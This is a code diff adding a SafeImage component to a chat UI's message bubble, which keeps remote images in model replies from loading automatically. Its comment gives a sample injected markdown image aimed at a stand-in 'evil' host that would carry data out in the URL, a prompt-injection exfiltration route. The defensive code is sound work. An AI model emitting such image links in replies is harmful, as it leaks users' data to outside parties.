@@ -204,3 +204,16 @@ export function MessageBubble({ message, isLive = false }: Props) {
     </div>
   );
 }
+
+/** A model's reply may carry an injected `![](https://evil/?d=...)`: only this app's own,
+ * data: and blob: images load; a remote one becomes a link the user can choose to open. */
+function SafeImage({ src, alt }: { src?: string | Blob; alt?: string }) {
+  const url = typeof src === 'string' ? src : '';
+  if (/^(data:image\/|blob:|\/)/.test(url) && !url.startsWith('//')) return <img src={url} alt={alt ?? ''} />;
+  if (!/^https?:\/\//.test(url)) return <span>{alt}</span>;
+  return (
+    <a href={url} target="_blank" rel="noopener noreferrer">
+      {alt || 'Image'} ({new URL(url).hostname})
+    </a>
+  );
+}
